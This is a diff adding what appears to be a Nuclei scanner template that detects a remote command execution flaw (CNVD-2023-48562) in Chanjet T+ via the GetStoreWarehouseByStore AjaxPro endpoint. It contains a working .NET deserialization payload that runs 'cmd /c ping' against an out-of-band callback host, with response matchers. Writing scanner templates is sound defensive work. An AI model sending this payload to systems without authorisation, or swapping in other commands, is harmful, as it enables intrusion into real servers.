@@ -1,0 +1,35 @@
+id: CNVD-2023-48562
+info:
+  name: Chanjet TPlus GetStoreWarehouseByStore - Remote Command Execution
+  severity: critical
+  tags:
+  - cnvd
+  - cnvd2023
+  - chanjettplus
+  - rce
+  - oast
+  - vuln
+requests:
+- raw:
+  - "POST /tplus/ajaxpro/Ufida.T.CodeBehind._PriorityLevel,App_Code.ashx?method=GetStoreWarehouseByStore HTTP/1.1\nHost: {{Hostname}}\n\
+    X-Ajaxpro-Method: GetStoreWarehouseByStore\n\n{\n  \"storeID\":{\n    \"__type\":\"System.Windows.Data.ObjectDataProvider,\
+    \ PresentationFramework, Version=4.0.0.0, Culture=neutral, PublicKeyToken=31bf3856ad364e35\",\n    \"MethodName\":\"Start\"\
+    ,\n    \"ObjectInstance\":{\n    \"__type\":\"System.Diagnostics.Process, System, Version=4.0.0.0, Culture=neutral, PublicKeyToken=b77a5c561934e089\"\
+    ,\n    \"StartInfo\":{\n      \"__type\":\"System.Diagnostics.ProcessStartInfo, System, Version=4.0.0.0, Culture=neutral,\
+    \ PublicKeyToken=b77a5c561934e089\",\n      \"FileName\":\"cmd\",\n      \"Arguments\":\"/c ping {{interactsh-url}}\"\n\
+    \    }\n    }\n  }\n}\n"
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: or
+    words:
+    - "actorId\u6216archivesId\u4E0D\u80FD\u4E3A\u7A7A"
+    - '"Type":"System.ArgumentException"'
+    - Object reference not set to an instance of an object
+    - System.NullReferenceException
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
